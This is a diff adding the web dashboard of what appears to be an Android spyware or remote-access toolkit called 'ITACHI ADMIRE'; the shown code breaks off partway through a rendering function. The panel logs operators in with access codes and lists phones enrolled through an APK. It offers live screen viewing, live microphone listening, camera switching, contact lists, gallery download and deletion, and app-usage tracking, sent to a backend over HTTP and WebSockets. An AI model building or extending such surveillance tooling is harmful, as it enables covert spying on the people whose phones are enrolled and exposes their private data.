@@ -1,0 +1,1211 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>ITACHI ADMIRE</title>
+<style>
+  :root{
+    --bg:#0b0d10; --bg2:#111418; --card:#161a20; --card2:#1d222a;
+    --border:#232a33; --text:#e6ebf2; --muted:#7c8798;
+    --blue:#2f7cff; --green:#22c55e; --yellow:#f5b800; --red:#ef4444;
+    --purple:#a855f7; --orange:#f97316;
+    --radius:16px;
+  }
+  *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    background:var(--bg); color:var(--text);
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    font-size:15px; line-height:1.45;
+    overflow-x:hidden;
+  }
+  button{font-family:inherit;color:inherit;cursor:pointer;border:none;background:none}
+  input{font-family:inherit}
+  a{color:var(--blue);text-decoration:none}
+
+  .wrap{max-width:560px;margin:0 auto;min-height:100vh;position:relative;padding-bottom:80px}
+
+  /* ---------- LOGIN ---------- */
+  #login{
+    min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;
+    padding:24px;
+  }
+  .logo-shield{
+    width:74px;height:74px;border-radius:18px;background:#2a2f38;
+    display:flex;align-items:center;justify-content:center;margin-bottom:18px;
+    box-shadow:0 0 0 1px #333a45 inset;
+  }
+  .logo-shield svg{width:40px;height:40px;stroke:#aeb8c7;fill:none;stroke-width:2}
+  .brand{font-size:26px;font-weight:800;letter-spacing:.5px;margin-bottom:4px}
+  .brand .x{color:var(--blue)}
+  .brand-sub{color:var(--muted);font-size:13px;margin-bottom:26px}
+  .login-card{
+    width:100%;max-width:360px;background:var(--card);border-radius:var(--radius);
+    padding:22px;border:1px solid var(--border);
+  }
+  .login-card h3{font-size:15px;font-weight:600;margin-bottom:14px;text-align:center}
+  .login-card input{
+    width:100%;padding:13px 14px;border-radius:10px;border:1px solid var(--border);
+    background:#0e1116;color:var(--text);font-size:15px;letter-spacing:1px;outline:none;
+    margin-bottom:12px;
+  }
+  .login-card input:focus{border-color:var(--blue)}
+  .btn{
+    width:100%;padding:13px;border-radius:10px;background:var(--blue);color:#fff;
+    font-weight:600;font-size:14px;transition:.15s;
+  }
+  .btn:active{transform:scale(.99)}
+  .btn.ghost{background:#20262f;color:var(--text)}
+  .login-toggle{display:flex;gap:8px;margin-bottom:16px;background:#0e1116;padding:4px;border-radius:10px}
+  .login-toggle button{
+    flex:1;padding:9px;border-radius:8px;font-size:13px;color:var(--muted);font-weight:600;
+  }
+  .login-toggle button.on{background:#232a33;color:var(--text)}
+  .login-err{color:var(--red);font-size:12px;text-align:center;min-height:16px;margin-top:10px}
+
+  /* ---------- TOP BAR ---------- */
+  .topbar{
+    position:sticky;top:0;z-index:30;background:rgba(11,13,16,.92);
+    backdrop-filter:blur(12px);padding:14px 16px;
+    display:flex;align-items:center;gap:12px;border-bottom:1px solid var(--border);
+  }
+  .topbar .back{
+    width:34px;height:34px;border-radius:10px;background:var(--card);
+    display:flex;align-items:center;justify-content:center;flex:0 0 auto;
+  }
+  .topbar .back svg{width:18px;height:18px;stroke:var(--text);fill:none;stroke-width:2.2}
+  .topbar .title{font-size:16px;font-weight:700;flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .status-pill{
+    font-size:11px;font-weight:700;padding:5px 10px;border-radius:20px;
+    background:#1a3a24;color:var(--green);display:flex;align-items:center;gap:5px;
+  }
+  .status-pill.off{background:#3a1a1a;color:var(--red)}
+  .status-dot{width:6px;height:6px;border-radius:50%;background:currentColor}
+  .logout-btn{font-size:12px;color:var(--muted);padding:6px 10px;border-radius:8px;background:var(--card)}
+
+  /* ---------- DEVICE LIST ---------- */
+  .list-head{padding:18px 16px 10px;display:flex;align-items:center;justify-content:space-between}
+  .list-head h2{font-size:18px;font-weight:800}
+  .list-head .count{font-size:12px;color:var(--muted)}
+  .device-row{
+    margin:0 12px 10px;padding:14px;border-radius:14px;background:var(--card);
+    border:1px solid var(--border);display:flex;align-items:center;gap:12px;
+    cursor:pointer;transition:.15s;
+  }
+  .device-row:active{transform:scale(.99)}
+  .dev-avatar{
+    width:48px;height:48px;border-radius:12px;background:#20262f;flex:0 0 auto;
+    display:flex;align-items:center;justify-content:center;font-weight:800;color:var(--blue);
+    font-size:18px;overflow:hidden;
+  }
+  .dev-avatar img{width:100%;height:100%;object-fit:cover}
+  .dev-info{flex:1;min-width:0}
+  .dev-info .name{font-size:15px;font-weight:700;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .dev-info .meta{font-size:12px;color:var(--muted);margin-top:2px}
+  .dev-online{
+    width:9px;height:9px;border-radius:50%;background:var(--green);flex:0 0 auto;
+    box-shadow:0 0 0 3px rgba(34,197,94,.2);
+  }
+  .dev-online.off{background:var(--muted);box-shadow:none}
+  .empty{
+    text-align:center;padding:60px 30px;color:var(--muted);
+  }
+  .empty svg{width:52px;height:52px;stroke:#3a4352;fill:none;stroke-width:1.6;margin-bottom:16px}
+  .empty h3{color:var(--text);font-size:15px;font-weight:600;margin-bottom:6px}
+  .empty p{font-size:13px}
+
+  /* ---------- DEVICE DETAIL ---------- */
+  .banner{
+    margin:12px;padding:12px 14px;border-radius:12px;background:#0f2c1b;
+    border:1px solid #1d4a30;display:flex;align-items:center;gap:10px;font-size:12.5px;
+  }
+  .banner .dot{width:8px;height:8px;border-radius:50%;background:var(--green)}
+  .banner.err{background:#2c1a0f;border-color:#4a2f1d}
+  .banner.err .dot{background:var(--orange)}
+  .banner span{color:var(--muted);flex:1}
+  .banner a{color:var(--blue);font-weight:600}
+
+  .card{
+    margin:12px;padding:16px;border-radius:var(--radius);background:var(--card);
+    border:1px solid var(--border);
+  }
+  .profile-head{display:flex;align-items:center;gap:8px;margin-bottom:14px}
+  .profile-head svg{width:16px;height:16px;stroke:var(--blue);fill:none;stroke-width:2}
+  .profile-head h3{font-size:14px;font-weight:700}
+  .profile-body{display:flex;gap:14px}
+  .profile-avatar{
+    width:92px;height:92px;border-radius:14px;background:#20262f;flex:0 0 auto;position:relative;
+    overflow:hidden;display:flex;align-items:center;justify-content:center;
+  }
+  .profile-avatar img{width:100%;height:100%;object-fit:cover}
+  .profile-avatar .edit{
+    position:absolute;bottom:6px;right:6px;width:26px;height:26px;border-radius:50%;
+    background:rgba(0,0,0,.75);display:flex;align-items:center;justify-content:center;
+  }
+  .profile-avatar .edit svg{width:13px;height:13px;stroke:#fff;fill:none;stroke-width:2}
+  .profile-rows{flex:1;display:flex;flex-direction:column;gap:9px}
+  .prow{display:flex;justify-content:space-between;font-size:13px}
+  .prow .k{color:var(--muted)}
+  .prow .v{font-weight:600}
+  .battery-bar{
+    height:5px;border-radius:3px;background:#20262f;margin-top:12px;overflow:hidden;
+    position:relative;
+  }
+  .battery-fill{height:100%;border-radius:3px;background:var(--green);transition:width .3s}
+  .battery-fill.low{background:var(--red)}
+  .battery-fill.mid{background:var(--yellow)}
+
+  .slider-row{display:flex;align-items:center;gap:12px;margin-top:14px}
+  .slider-row svg{width:20px;height:20px;stroke:var(--muted);fill:none;stroke-width:2;flex:0 0 auto}
+  .slider{
+    flex:1;height:34px;border-radius:10px;background:#0e1116;position:relative;
+    overflow:hidden;cursor:pointer;
+  }
+  .slider .fill{position:absolute;left:0;top:0;bottom:0;border-radius:10px;transition:width .1s}
+  .slider.bright .fill{background:var(--yellow)}
+  .slider.vol .fill{background:var(--blue)}
+  .slider .knob{
+    position:absolute;top:2px;bottom:2px;width:4px;background:#fff;border-radius:2px;
+    transition:left .1s;
+  }
+
+  .tile-grid{
+    display:grid;grid-template-columns:repeat(4,1fr);gap:10px;margin:12px;
+  }
+  .tile{
+    aspect-ratio:1;border-radius:14px;background:var(--card);border:1px solid var(--border);
+    display:flex;flex-direction:column;align-items:center;justify-content:center;
+    gap:7px;cursor:pointer;transition:.15s;
+  }
+  .tile:active{transform:scale(.96);background:var(--card2)}
+  .tile svg{width:24px;height:24px;stroke:var(--text);fill:none;stroke-width:2}
+  .tile .lbl{font-size:10.5px;color:var(--muted);font-weight:600;text-align:center;line-height:1.2;padding:0 4px}
+  .tile.green svg{stroke:var(--green)}
+  .tile.blue svg{stroke:var(--blue)}
+  .tile.red svg{stroke:var(--red)}
+  .tile.yellow svg{stroke:var(--yellow)}
+
+  /* ---------- BOTTOM TABS ---------- */
+  .tabs{
+    position:fixed;bottom:0;left:0;right:0;z-index:40;
+    background:rgba(11,13,16,.96);backdrop-filter:blur(12px);
+    border-top:1px solid var(--border);
+    display:flex;max-width:560px;margin:0 auto;padding:8px 0 calc(8px + env(safe-area-inset-bottom));
+  }
+  .tab{
+    flex:1;display:flex;flex-direction:column;align-items:center;gap:4px;
+    padding:6px;color:var(--muted);font-size:10.5px;font-weight:600;
+  }
+  .tab svg{width:22px;height:22px;stroke:currentColor;fill:none;stroke-width:1.8}
+  .tab.on{color:var(--blue)}
+
+  /* ---------- SUB-PAGE HEADER ---------- */
+  .page-head{
+    padding:16px 16px 8px;display:flex;align-items:center;justify-content:space-between;
+  }
+  .page-head h2{font-size:18px;font-weight:800}
+  .page-head .right{display:flex;align-items:center;gap:8px;color:var(--muted);font-size:13px}
+
+  .search{
+    margin:8px 12px;padding:11px 14px;border-radius:12px;background:var(--card);
+    border:1px solid var(--border);display:flex;align-items:center;gap:10px;
+  }
+  .search svg{width:18px;height:18px;stroke:var(--muted);fill:none;stroke-width:2}
+  .search input{
+    flex:1;background:none;border:none;color:var(--text);font-size:14px;outline:none;
+  }
+
+  .contact-row{
+    margin:0 12px 8px;padding:12px 14px;border-radius:14px;background:var(--card);
+    border:1px solid var(--border);display:flex;align-items:center;gap:12px;
+  }
+  .contact-avatar{
+    width:42px;height:42px;border-radius:50%;background:#20262f;flex:0 0 auto;
+    display:flex;align-items:center;justify-content:center;font-weight:700;color:var(--blue);
+  }
+  .contact-info{flex:1;min-width:0}
+  .contact-info .n{font-size:14px;font-weight:600;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .contact-info .p{font-size:12px;color:var(--muted);margin-top:2px}
+  .icon-btn{
+    width:36px;height:36px;border-radius:50%;display:flex;align-items:center;justify-content:center;
+    flex:0 0 auto;
+  }
+  .icon-btn.call{background:#1a3a24;color:var(--green)}
+  .icon-btn.msg{background:#1a2c4a;color:var(--blue)}
+  .icon-btn svg{width:16px;height:16px;stroke:currentColor;fill:none;stroke-width:2}
+
+  /* ---------- VNC VIEWER ---------- */
+  .vnc-view{
+    position:fixed;inset:0;z-index:100;background:#000;display:none;
+    flex-direction:column;
+  }
+  .vnc-view.on{display:flex}
+  .vnc-frame{flex:1;background:#000;display:flex;align-items:center;justify-content:center;overflow:hidden}
+  .vnc-frame img{max-width:100%;max-height:100%;object-fit:contain}
+  .vnc-ctrl{
+    padding:16px 16px calc(16px + env(safe-area-inset-bottom));
+    background:#0b0d10;display:flex;justify-content:center;gap:18px;
+  }
+  .vnc-btn{
+    width:56px;height:56px;border-radius:50%;display:flex;flex-direction:column;
+    align-items:center;justify-content:center;gap:3px;font-size:10px;
+    background:#20262f;color:var(--muted);
+  }
+  .vnc-btn svg{width:22px;height:22px;stroke:currentColor;fill:none;stroke-width:2}
+  .vnc-btn.blue{background:var(--blue);color:#fff}
+  .vnc-btn.red{background:var(--red);color:#fff}
+  .vnc-btn.on{background:#1a3a24;color:var(--green)}
+  .vnc-top{
+    position:absolute;top:0;left:0;right:0;padding:14px 16px;z-index:2;
+    display:flex;justify-content:space-between;
+    background:linear-gradient(180deg,rgba(0,0,0,.8),transparent);
+  }
+  .vnc-top button{
+    width:38px;height:38px;border-radius:50%;background:rgba(20,22,28,.85);
+    display:flex;align-items:center;justify-content:center;
+  }
+  .vnc-top button svg{width:18px;height:18px;stroke:#fff;fill:none;stroke-width:2}
+
+  /* ---------- LIVE AUDIO ---------- */
+  .audio-view{
+    position:fixed;inset:0;z-index:100;background:#000;display:none;
+    flex-direction:column;
+  }
+  .audio-view.on{display:flex}
+  .audio-center{
+    flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:24px;
+  }
+  .audio-ring{
+    width:180px;height:180px;border-radius:50%;background:#151a21;
+    display:flex;align-items:center;justify-content:center;position:relative;
+    box-shadow:0 0 0 1px #232a33 inset;
+  }
+  .audio-ring::after{
+    content:"";position:absolute;inset:-14px;border-radius:50%;
+    border:2px dashed var(--green);opacity:.35;
+    animation:spin 12s linear infinite;
+  }
+  .audio-ring.muted::after{border-color:var(--red)}
+  .audio-ring svg{width:64px;height:64px;stroke:var(--green);fill:none;stroke-width:2.2}
+  .audio-ring.muted svg{stroke:var(--red)}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .waveform{
+    width:260px;height:34px;display:flex;align-items:center;justify-content:center;gap:2px;
+  }
+  .waveform .bar{
+    width:3px;border-radius:2px;background:var(--green);
+    height:6px;transition:height .1s;
+  }
+  .waveform.muted .bar{background:var(--red);height:2px}
+  .live-tag{color:var(--green);font-size:13px;font-weight:700;letter-spacing:1.5px}
+
+  /* ---------- GALLERY ---------- */
+  .gallery-tabs{display:flex;gap:8px;padding:8px 12px}
+  .gallery-tab{
+    padding:9px 16px;border-radius:20px;font-size:13px;font-weight:600;
+    background:var(--card);color:var(--muted);border:1px solid var(--border);
+    display:flex;align-items:center;gap:6px;
+  }
+  .gallery-tab.on{background:var(--blue);color:#fff;border-color:var(--blue)}
+  .gallery-tab .cnt{
+    font-size:11px;padding:2px 7px;border-radius:10px;
+    background:rgba(255,255,255,.15);
+  }
+  .gallery-grid{
+    display:grid;grid-template-columns:repeat(3,1fr);gap:6px;padding:6px 12px;
+  }
+  .g-item{
+    aspect-ratio:1;border-radius:10px;background:var(--card);overflow:hidden;
+    position:relative;cursor:pointer;
+  }
+  .g-item img{width:100%;height:100%;object-fit:cover}
+  .g-item .dl{
+    position:absolute;top:5px;right:5px;width:26px;height:26px;border-radius:50%;
+    background:rgba(47,124,255,.9);display:flex;align-items:center;justify-content:center;
+  }
+  .g-item .dl svg{width:13px;height:13px;stroke:#fff;fill:none;stroke-width:2.2}
+  .g-item .del{
+    position:absolute;bottom:5px;left:5px;width:26px;height:26px;border-radius:50%;
+    background:rgba(239,68,68,.9);display:flex;align-items:center;justify-content:center;
+  }
+  .g-item .del svg{width:13px;height:13px;stroke:#fff;fill:none;stroke-width:2.2}
+  .g-item .date{
+    position:absolute;bottom:4px;right:6px;font-size:10px;color:#fff;
+    background:rgba(0,0,0,.55);padding:2px 5px;border-radius:5px;
+  }
+
+  /* ---------- USAGE ---------- */
+  .donut-wrap{display:flex;flex-direction:column;align-items:center;padding:20px}
+  .donut{position:relative;width:200px;height:200px}
+  .donut-center{
+    position:absolute;inset:0;display:flex;flex-direction:column;
+    align-items:center;justify-content:center;
+  }
+  .donut-center .big{font-size:30px;font-weight:800}
+  .donut-center .small{font-size:11px;color:var(--muted);letter-spacing:1px;margin-top:4px}
+  .legend{display:flex;flex-wrap:wrap;gap:10px 16px;padding:0 16px 16px;font-size:12px}
+  .legend .li{display:flex;align-items:center;gap:6px}
+  .legend .dot{width:8px;height:8px;border-radius:50%}
+  .legend .name{color:var(--muted)}
+  .legend .val{font-weight:600}
+
+  .usage-row{
+    margin:0 12px 8px;padding:12px 14px;border-radius:12px;background:var(--card);
+    border:1px solid var(--border);display:flex;align-items:center;gap:12px;
+  }
+  .usage-icon{
+    width:40px;height:40px;border-radius:10px;background:#20262f;flex:0 0 auto;
+    display:flex;align-items:center;justify-content:center;font-weight:800;color:var(--blue);
+    font-size:15px;overflow:hidden;
+  }
+  .usage-icon img{width:100%;height:100%;object-fit:cover}
+  .usage-info{flex:1;min-width:0}
+  .usage-info .n{font-size:14px;font-weight:600}
+  .usage-info .p{font-size:11px;color:var(--muted)}
+  .usage-time{font-size:14px;font-weight:700;color:var(--blue);flex:0 0 auto}
+
+  /* ---------- TOAST ---------- */
+  .toast{
+    position:fixed;bottom:88px;left:50%;transform:translateX(-50%) translateY(20px);
+    background:#20262f;color:var(--text);padding:11px 18px;border-radius:24px;
+    font-size:13px;font-weight:600;opacity:0;pointer-events:none;transition:.25s;
+    z-index:200;box-shadow:0 6px 24px rgba(0,0,0,.5);max-width:90%;
+  }
+  .toast.on{opacity:1;transform:translateX(-50%) translateY(0)}
+
+  .hidden{display:none !important}
+  .spinner{
+    width:22px;height:22px;border:2.5px solid var(--border);border-top-color:var(--blue);
+    border-radius:50%;animation:spin 0.8s linear infinite;margin:0 auto;
+  }
+</style>
+</head>
+<body>
+
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- LOGIN                                                          -->
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<div id="login" class="wrap">
+  <div class="logo-shield">
+    <svg viewBox="0 0 24 24"><path d="M12 2L4 5v6c0 5 3.5 9.5 8 11 4.5-1.5 8-6 8-11V5l-8-3z"/><path d="M9 12l2 2 4-4"/></svg>
+  </div>
+  <div class="brand">ITACHI <span class="x">ADMIRE</span></div>
+  <div class="brand-sub">enter your access code</div>
+
+  <div class="login-card">
+    <div class="login-toggle">
+      <button id="tabUser" class="on">User code</button>
+      <button id="tabAdmin">Admin key</button>
+    </div>
+    <input id="codeInput" type="text" placeholder="XXXX-XXXX-XXXX" autocomplete="off" spellcheck="false">
+    <button class="btn" id="loginBtn">Sign in</button>
+    <div class="login-err" id="loginErr"></div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- DEVICE LIST                                                    -->
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<div id="devicesPage" class="wrap hidden">
+  <div class="topbar">
+    <div class="back" onclick="doLogout()">
+      <svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg>
+    </div>
+    <div class="title">ITACHI ADMIRE</div>
+    <div class="logout-btn" onclick="doLogout()">Logout</div>
+  </div>
+
+  <div class="list-head">
+    <h2>Devices</h2>
+    <div class="count" id="devCount">loading…</div>
+  </div>
+
+  <div id="devList"></div>
+  <div id="devEmpty" class="empty hidden">
+    <svg viewBox="0 0 24 24"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12" y2="18.01"/></svg>
+    <h3>No devices connected yet</h3>
+    <p>Enroll an APK with your enroll key to see it here.</p>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- DEVICE DETAIL — MONITOR                                        -->
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<div id="detailPage" class="wrap hidden">
+  <div class="topbar">
+    <div class="back" onclick="backToList()">
+      <svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg>
+    </div>
+    <div class="title" id="detailTitle">—</div>
+    <div class="status-pill" id="detailStatus"><span class="status-dot"></span><span id="detailStatusTxt">Offline</span></div>
+  </div>
+
+  <div id="detailBody"></div>
+
+  <div class="tabs" id="detailTabs">
+    <div class="tab on" data-tab="monitor">
+      <svg viewBox="0 0 24 24"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+      <span>Monitor</span>
+    </div>
+    <div class="tab" data-tab="social">
+      <svg viewBox="0 0 24 24"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg>
+      <span>Social</span>
+    </div>
+    <div class="tab" data-tab="control">
+      <svg viewBox="0 0 24 24"><line x1="4" y1="21" x2="4" y2="14"/><line x1="4" y1="10" x2="4" y2="3"/><line x1="12" y1="21" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="3"/><line x1="20" y1="21" x2="20" y2="16"/><line x1="20" y1="12" x2="20" y2="3"/><line x1="1" y1="14" x2="7" y2="14"/><line x1="9" y1="8" x2="15" y2="8"/><line x1="17" y1="16" x2="23" y2="16"/></svg>
+      <span>Control</span>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- SUB-PAGE (contacts, gallery, usage, etc.)                      -->
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<div id="subPage" class="wrap hidden">
+  <div class="topbar">
+    <div class="back" onclick="closeSub()">
+      <svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg>
+    </div>
+    <div class="title" id="subTitle">—</div>
+    <div id="subRight"></div>
+  </div>
+  <div id="subBody"></div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- VNC VIEWER                                                     -->
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<div id="vncView" class="vnc-view">
+  <div class="vnc-top">
+    <button onclick="closeVNC()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
+    <button><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="8.01"/></svg></button>
+  </div>
+  <div class="vnc-frame" id="vncFrame">
+    <div class="spinner"></div>
+  </div>
+  <div class="vnc-ctrl">
+    <div class="vnc-btn" id="vncMute" onclick="toggleVncMute()">
+      <svg viewBox="0 0 24 24"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/></svg>
+      <span id="vncMuteTxt">Mute</span>
+    </div>
+    <div class="vnc-btn" onclick="vncCmd('flip')">
+      <svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 0 1-9 9c-2.5 0-4.8-1-6.5-2.7"/><path d="M3 12a9 9 0 0 1 9-9c2.5 0 4.8 1 6.5 2.7"/></svg>
+      <span>Flip</span>
+    </div>
+    <div class="vnc-btn blue" onclick="vncCmd('speaker')">
+      <svg viewBox="0 0 24 24"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M19.07 4.93a10 10 0 0 1 0 14.14"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/></svg>
+      <span>Speaker</span>
+    </div>
+    <div class="vnc-btn red" onclick="closeVNC()">
+      <svg viewBox="0 0 24 24"><path d="M10.68 13.31a16 16 0 0 0 3.41 2.6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7 2 2 0 0 1 1.72 2v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/></svg>
+      <span>End</span>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- LIVE AUDIO                                                     -->
+<!-- ═══════════════════════════════════════════════════════════════ -->
+<div id="audioView" class="audio-view">
+  <div class="vnc-top">
+    <button onclick="closeAudio()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
+  </div>
+  <div class="audio-center">
+    <div class="audio-ring" id="audioRing">
+      <svg viewBox="0 0 24 24"><rect x="9" y="2" width="6" height="12" rx="3"/><path d="M5 10v1a7 7 0 0 0 14 0v-1"/><line x1="12" y1="19" x2="12" y2="22"/></svg>
+    </div>
+    <div class="waveform" id="waveform"></div>
+    <div class="live-tag">* LIVE</div>
+  </div>
+  <div class="vnc-ctrl">
+    <div class="vnc-btn" id="audioMuteBtn" onclick="toggleAudioMute()">
+      <svg viewBox="0 0 24 24"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/></svg>
+      <span id="audioMuteTxt">Mute</span>
+    </div>
+    <div class="vnc-btn blue">
+      <svg viewBox="0 0 24 24"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/></svg>
+      <span>Speaker</span>
+    </div>
+    <div class="vnc-btn red" onclick="closeAudio()">
+      <svg viewBox="0 0 24 24"><path d="M10.68 13.31a16 16 0 0 0 3.41 2.6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7 2 2 0 0 1 1.72 2v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/></svg>
+      <span>End</span>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+/* ═══════════════════════════════════════════════════════════════
+   CONFIG — set this to your backend URL
+   ═══════════════════════════════════════════════════════════════ */
+const API_BASE = "https://your-backend.onrender.com";
+const WS_BASE  = API_BASE.replace(/^http/, "ws");
+
+/* ═══════════════════════════════════════════════════════════════ */
+let state = {
+  role: null,          // 'admin' | 'user'
+  name: null,
+  devices: [],
+  currentDevice: null,
+  currentTab: 'monitor',
+  ws: null,
+  vncDeviceId: null,
+  audioDeviceId: null,
+  audioMuted: false,
+  vncMuted: false,
+};
+
+/* ─── helpers ─────────────────────────────────────────────── */
+const $ = id => document.getElementById(id);
+function show(id){ $(id).classList.remove('hidden'); }
+function hide(id){ $(id).classList.add('hidden'); }
+function toast(msg, ms=2200){
+  const t = $('toast'); t.textContent = msg; t.classList.add('on');
+  clearTimeout(window._toastT); window._toastT = setTimeout(()=>t.classList.remove('on'), ms);
+}
+async function api(path, opts={}){
+  const r = await fetch(API_BASE + path, {
+    credentials: 'include',
+    headers: { 'Content-Type': 'application/json', ...(opts.headers||{}) },
+    ...opts,
+  });
+  let data = null;
+  try { data = await r.json(); } catch(e){}
+  if (!r.ok) throw new Error((data && data.detail) || `HTTP ${r.status}`);
+  return data;
+}
+
+/* ─── login ───────────────────────────────────────────────── */
+let loginMode = 'user';
+$('tabUser').onclick = () => { loginMode='user'; $('tabUser').classList.add('on'); $('tabAdmin').classList.remove('on');
+  $('codeInput').placeholder='XXXX-XXXX-XXXX'; $('loginErr').textContent=''; };
+$('tabAdmin').onclick = () => { loginMode='admin'; $('tabAdmin').classList.add('on'); $('tabUser').classList.remove('on');
+  $('codeInput').placeholder='master key'; $('loginErr').textContent=''; };
+
+$('loginBtn').onclick = doLogin;
+$('codeInput').addEventListener('keydown', e => { if(e.key === 'Enter') doLogin(); });
+
+async function doLogin(){
+  const val = $('codeInput').value.trim();
+  if(!val){ $('loginErr').textContent='enter a code'; return; }
+  $('loginErr').textContent='';
+  try {
+    const ep = loginMode === 'admin' ? '/api/auth/admin/login' : '/api/auth/user/login';
+    const body = loginMode === 'admin' ? {master_key: val} : {code: val};
+    const r = await api(ep, {method:'POST', body: JSON.stringify(body)});
+    state.role = r.role; state.name = r.name || null;
+    hide('login'); show('devicesPage');
+    loadDevices();
+    connectDashboardWS();
+  } catch(e){
+    $('loginErr').textContent = e.message || 'login failed';
+  }
+}
+
+async function doLogout(){
+  try { await api('/api/auth/logout', {method:'POST'}); } catch(e){}
+  state.role = null; state.devices = []; state.currentDevice = null;
+  if(state.ws){ state.ws.close(); state.ws = null; }
+  hide('devicesPage'); hide('detailPage'); hide('subPage');
+  show('login');
+  $('codeInput').value = '';
+}
+
+/* ─── devices list ────────────────────────────────────────── */
+async function loadDevices(){
+  try {
+    const list = await api('/api/devices');
+    state.devices = list;
+    renderDeviceList();
+  } catch(e){
+    toast('Failed to load devices: ' + e.message);
+    $('devCount').textContent = '0';
+    $('devEmpty').classList.remove('hidden');
+  }
+}
+
+function renderDeviceList(){
+  $('devCount').textContent = state.devices.length + ' total';
+  const wrap = $('devList');
+  wrap.innerHTML = '';
+  if(state.devices.length === 0){
+    $('devEmpty').classList.remove('hidden');
+    return;
+  }
+  $('devEmpty').classList.add('hidden');
+  state.devices.forEach(d => {
+    const row = document.createElement('div');
+    row.className = 'device-row';
+    const initial = (d.model || d.device_uid || '?').slice(0,1).toUpperCase();
+    const online = d.is_online || d.status === 'online';
+    row.innerHTML = `
+      <div class="dev-avatar">${d.avatar_url ? `<img src="${d.avatar_url}">` : initial}</div>
+      <div class="dev-info">
+        <div class="name">${d.model || d.device_uid || 'Unknown device'}</div>
+        <div class="meta">${online ? 'Online' : 'Offline'}${d.battery!=null ? ' · ' + d.battery + '%' : ''}</div>
+      </div>
+      <div class="dev-online ${online ? '' : 'off'}"></div>
+    `;
+    row.onclick = () => openDevice(d.id);
+    wrap.appendChild(row);
+  });
+}
+
+/* ─── device detail ───────────────────────────────────────── */
+async function openDevice(id){
+  const d = state.devices.find(x => x.id === id);
+  if(!d) return;
+  state.currentDevice = d;
+  state.currentTab = 'monitor';
+  $('detailTitle').textContent = d.model || d.device_uid || 'Device';
+  const online = d.is_online || d.status === 'online';
+  $('detailStatus').className = 'status-pill ' + (online ? '' : 'off');
+  $('detailStatusTxt').textContent = online ? 'Online' : 'Offline';
+  hide('devicesPage'); show('detailPage');
+  updateTabs();
+  renderDetail();
+}
+
+function backToList(){
+  hide('detailPage'); hide('subPage'); show('devicesPage');
+  state.currentDevice = null;
+  loadDevices();
+}
+
+document.querySelectorAll('#detailTabs .tab').forEach(t => {
+  t.onclick = () => {
+    state.currentTab = t.dataset.tab;
+    updateTabs();
+    renderDetail();
+  };
+});
+function updateTabs(){
+  document.querySelectorAll('#detailTabs .tab').forEach(t => {
+    t.classList.toggle('on', t.dataset.tab === state.currentTab);
+  });
+}
+
+function renderDetail(){
+  const d = state.currentDevice;
+  if(!d) return;
+  const body = $('detailBody');
+  body.innerHTML = '';
+
